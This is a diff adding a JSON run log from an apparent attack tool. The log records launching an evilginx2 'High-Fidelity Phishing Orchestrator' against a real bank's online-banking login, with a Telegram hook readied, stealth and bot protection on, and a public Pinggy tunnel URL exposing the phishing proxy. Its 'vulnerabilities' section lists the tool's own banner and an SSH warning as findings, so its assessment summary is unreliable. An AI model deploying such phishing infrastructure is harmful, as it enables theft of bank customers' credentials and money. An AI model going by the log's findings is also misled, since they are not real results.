@@ -1,0 +1,43 @@
+{
+    "task_id": "evilginx2_1766760432",
+    "target": "https://www.unionbankph.com/unionbankonline/secure-login",
+    "mission_type": "Manual EVILGINX2",
+    "started_at": "2025-12-27T06:47:12.301008",
+    "finished_at": "2025-12-27T06:54:51.500516",
+    "steps": [
+        {
+            "tool": "evilginx2",
+            "phase": "MANUAL",
+            "cmd": "python3 -u /Users/hades/Desktop/DissectX/src/infrastructure/tools/deployable_tools/evilginx_wrapper.py -t https://www.unionbankph.com/unionbankonline/secure-login",
+            "status": "completed",
+            "output_snapshot": [
+                "\ud83d\udd77\ufe0f SPIDERMAN MODE ACTIVATED \ud83d\udd77\ufe0f",
+                "==============================",
+                "High-Fidelity Phishing Orchestrator",
+                "> Stealth Shield: ACTIVE",
+                "> Telegram Hook:  READY",
+                "> Bot Protection: MAX",
+                "[*] \ud83c\udfaf TARGET ACQUIRED: https://www.unionbankph.com/unionbankonline/secure-login",
+                "[*] \ud83d\ude80 Initializing Infrastructure in parallel...",
+                "[*] \ud83e\uddf9 Cleaning up port 8080...",
+                "[*] \ud83e\uddf9 Cleaning up port 4300...",
+                "[*] \ud83d\ude87 Tunnel Mode: Initializing infrastructure...",
+                "[*] Preferring Pinggy.io as per user override.",
+                "[*] \ud83d\ude87 Initializing Secure Tunnel (Pinggy.io)...",
+                "[DEBUG-PINGGY] Pseudo-terminal will not be allocated because stdin is not a terminal.",
+                "[DEBUG-PINGGY] Warning: Permanently added '[free.pinggy.io]:443' (RSA) to the list of known hosts.",
+                "[DEBUG-PINGGY] Allocated port 9 for remote forward to 127.0.0.1:8080",
+                "[DEBUG-PINGGY] You are authenticated as hadessaliffeurr@gmail.com",
+                "[DEBUG-PINGGY] Your tunnel will expire in 60 minutes. Upgrade to Pinggy Pro to get unrestricted tunnels. https://dashboard.pinggy.io",
+                "[DEBUG-PINGGY] http://dvuoj-143-44-185-230.a.free.pinggy.link",
+                "[+] Tunnel URL Detected: http://dvuoj-143-44-185-230.a.free.pinggy.link"
+            ]
+        }
+    ],
+    "vulnerabilities": [
+        "High-Fidelity Phishing Orchestrator",
+        "[DEBUG-PINGGY] Warning: Permanently added '[free.pinggy.io]:443' (RSA) to the list of known hosts."
+    ],
+    "exploits": [],
+    "summary": "Assessment complete. 2 vulnerabilities identified."
+}
